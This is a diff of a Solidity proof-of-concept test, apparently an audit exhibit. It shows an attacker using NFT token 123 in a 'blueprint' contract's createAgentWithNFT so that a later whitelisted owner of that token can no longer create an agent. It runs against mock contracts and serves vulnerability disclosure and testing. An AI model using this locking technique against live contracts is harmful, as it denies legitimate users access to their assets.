@@ -5,53 +5,51 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_434_L02_r1 is ExhibitHarness {
-    MockERC721 nft;
-    address constant BOB1 = address(0xB0B1);
-    address constant BOB2 = address(0xB0B2);
-    address constant ALICE = address(0xA11CE);
-    bytes4 constant CREATE_AGENT_WHITELIST_SELECTOR =
-        bytes4(keccak256("createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)"));
-
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _victim(BOB2);
-        _attacker(ALICE);
+
+        address alice = address(0xA11CE);
+        address bob = address(0xB0B);
+        address carol = address(0xCA201);
+
+        _victim(bob);
+        _attacker(alice);
         _protocol(address(blueprint));
 
-        _setup();
-
-        // Probe before: Bob1 (whitelisted) creates agent with fresh NFT 456
-        bytes memory dataBefore = abi.encodeWithSelector(
-            CREATE_AGENT_WHITELIST_SELECTOR,
-            bytes32(uint256(1)), "proposal1", address(0), "url1", 456
-        );
-        vm.prank(BOB1);
-        (bool okBefore, ) = _probe("whitelistAgentCreation", address(blueprint), dataBefore);
-        assertTrue(okBefore, "before probe failed");
-
-        // Attacker Alice uses NFT 123, setting nftTokenIdMap[123] = Pickup
-        vm.prank(ALICE);
-        blueprint.createAgentWithNFT(bytes32(uint256(2)), "proposal2", address(0), "url2", 123);
-
-        // Transfer NFT 123 to Bob2 (mock mint overwrites owner)
-        nft.mint(BOB2, 123);
-
-        // Probe after: Bob2 (whitelisted, new owner) tries to use token 123
-        bytes memory dataAfter = abi.encodeWithSelector(
-            CREATE_AGENT_WHITELIST_SELECTOR,
-            bytes32(uint256(3)), "proposal3", address(0), "url3", 123
-        );
-        vm.prank(BOB2);
-        (bool okAfter, ) = _probe("whitelistAgentCreation", address(blueprint), dataAfter);
-        assertFalse(okAfter, "after probe should fail");
-    }
-
-    function _setup() private {
-        nft = new MockERC721();
+        MockERC721 nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(BOB1);
-        blueprint.addWhitelistAddress(BOB2);
-        nft.mint(BOB1, 456);
-        nft.mint(ALICE, 123);
+        blueprint.addWhitelistAddress(carol);
+        blueprint.addWhitelistAddress(bob);
+
+        nft.mint(carol, 124);
+        nft.mint(alice, 123);
+
+        bytes32 projectId1 = keccak256("project1");
+        bytes32 projectId2 = keccak256("project2");
+        bytes32 projectId3 = keccak256("project3");
+
+        bytes memory dataBefore = abi.encodeWithSignature(
+            "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
+            projectId2, "proposal", address(0), "url", 124
+        );
+        vm.prank(carol);
+        bool okBefore = _probe("whitelistCreate", address(blueprint), dataBefore);
+
+        // Attack: Alice uses tokenId 123, locking it
+        vm.prank(alice);
+        blueprint.createAgentWithNFT(projectId1, "proposal", address(0), "url", 123);
+
+        // Simulate transfer of NFT 123 to Bob
+        nft.mint(bob, 123);
+
+        bytes memory dataAfter = abi.encodeWithSignature(
+            "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
+            projectId3, "proposal", address(0), "url", 123
+        );
+        vm.prank(bob);
+        bool okAfter = _probe("whitelistCreate", address(blueprint), dataAfter);
+
+        assertTrue(okBefore, "before probe failed");
+        assertFalse(okAfter, "after probe succeeded - whitelist bypasses lock");
     }
 }
